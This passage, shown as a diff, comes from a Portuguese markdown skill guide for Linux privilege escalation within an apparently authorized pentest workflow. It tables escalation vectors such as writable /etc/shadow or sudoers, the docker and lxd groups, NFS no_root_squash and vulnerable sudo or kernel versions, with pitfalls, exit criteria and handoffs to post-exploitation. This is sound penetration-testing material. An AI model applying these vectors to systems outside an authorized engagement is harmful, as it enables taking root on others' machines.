+| Diretório de carga automática de interpretador gravável | Arquivo carregado por processo de root | Sim | [vetores-cron-path-servicos.md](vetores-cron-path-servicos.md) |
+| Socket ou serviço de root acessível localmente | Docker socket, Redis, API interna | Depende | [vetores-cron-path-servicos.md](vetores-cron-path-servicos.md) |
+| `/etc/passwd`, `/etc/shadow`, `/etc/sudoers` legível ou gravável | Leitura de hash; escrita | Escrita: sim | [vetores-arquivos-grupos-nfs.md](vetores-arquivos-grupos-nfs.md) |
+| Grupo `docker`, `lxd`, `disk`, `shadow`, `adm` | Conforme o grupo | Contêiner criado | [vetores-arquivos-grupos-nfs.md](vetores-arquivos-grupos-nfs.md) |
+| Export NFS com `no_root_squash` | SUID plantado pelo cliente | Sim | [vetores-arquivos-grupos-nfs.md](vetores-arquivos-grupos-nfs.md) |
+| Versão vulnerável de kernel, sudo ou polkit | Exploit de CVE | Sim | [exploits-cve.md](exploits-cve.md) |
+
+O que faz um teste válido parecer negativo:
+
+- `sudo` com `secure_path` ou `env_reset` ignora o seu `PATH` e variáveis: o truque de PATH via sudo só existe se a regra os relaxa.
+- Sistema de arquivos montado com `nosuid` anula SUID plantado ali (comum em `/tmp`, `/dev/shm`, NFS).
+- `bash` e `dash` largam o euid ao iniciar sem `-p`: SUID em shell "não funciona" por isso.
+- Cron de root pode não estar em nenhum crontab legível; só a observação de processos mostra.
+- Wildcard só é explorável se o `*` expande num diretório gravável por você e o comando aceita a opção injetada.
+
+**Estado de verificação (2026-11-27).** Opções de `sudo`, `find`, `getcap`, `ss`, `systemctl`, `openssl passwd`, `tar` e `linpeas.sh` conferidas com `--help` ou `man`; nenhum método de abuso foi executado, e `pspy` e `linux-exploit-suggester.sh` não estavam instalados. Detalhe em [ferramentas-e-verificacao.md](ferramentas-e-verificacao.md).
+
+## Critério de saída
+
+- **Pedido completo:** `uid=0` provado com vetor e caminho reproduzível no `log.md`; ou cada linha da tabela de sinais tem veredito com evidência.
+- **Pedido parcial:** o vetor pedido tem veredito; os demais ficam "não avaliado", nomeados.
+- **Em qualquer caso:** a tabela de alterações está fechada (removido ou restaurado e conferido, ou pendência com caminho e motivo; túnel ou sessão que a skill seguinte usa segue aberto, com ela nomeada na linha) e o saldo de tentativas está atualizado.
+- Pare antes disso se o host ficar instável, numa condição de parada do contrato, ou quando só restar exploit sem permissão.
+
+## Próxima skill
+
+| Resultado | Vai para | Entrega |
+|---|---|---|
+| Root obtido | `post-exploitation` | O vetor reproduzível e o que já foi enumerado |
+| Serviço interno ou sub-rede descobertos | `pivoting-tunneling` | Host, porta ou rede, evidência de escopo |
+| Versão de kernel, sudo ou polkit pede escolha de CVE | `cve-watch` | Produto, versão exata, distribuição |
+| Senha candidata que aponta para outro host ou serviço | `post-exploitation` | Credencial, origem, saldo |
+| Bloqueio legítimo | `progression` | `log.md` com os vetores descartados |
+| Caminho registrado e alterações fechadas | `report-retest` | `log.md` |
+
+## Recursos
+
+- [enumeracao.md](enumeracao.md) — leitura inicial, enumeração manual, linPEAS e pspy com transferência e remoção. Abra nos passos 2 a 4.
+- [vetores-sudo-suid-capabilities.md](vetores-sudo-suid-capabilities.md) — conferência e prova por regra de sudo, binário SUID e capability. Abra no passo 7.
+- [vetores-cron-path-servicos.md](vetores-cron-path-servicos.md) — tarefas agendadas, wildcard, PATH, carga automática de interpretador, sockets e serviços locais, com cópia e restauração. Abra no passo 8.
+- [vetores-arquivos-grupos-nfs.md](vetores-arquivos-grupos-nfs.md) — arquivos sensíveis graváveis, grupos privilegiados e NFS. Abra no passo 9.
+- [exploits-cve.md](exploits-cve.md) — como levantar versão, o que conferir antes de rodar um PoC e a lista de CVEs recorrentes, com data. Abra no passo 10, depois do gate.
+- [ferramentas-e-verificacao.md](ferramentas-e-verificacao.md) — ferramentas e o que foi conferido em qual versão. Abra quando um comando faltar ou recusar uma flag.
+
+## Referências
+
+Consultadas em 2026-11-27.
+
+- [GTFOBins](https://gtfobins.github.io/) — método por binário (sudo, SUID, capabilities).
+- [PEASS-ng](https://github.com/peass-ng/PEASS-ng) — opções do linPEAS.
+- [pspy](https://github.com/DominicBreuker/pspy)
+- [sudo — manual do sudoers](https://www.sudo.ws/docs/man/sudoers.man/) e [avisos de segurança](https://www.sudo.ws/security/advisories/)
+- [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html)
+- `docs/engagement-contract.md` — campos do contrato, estados, saldo de tentativas e tabela de alterações.
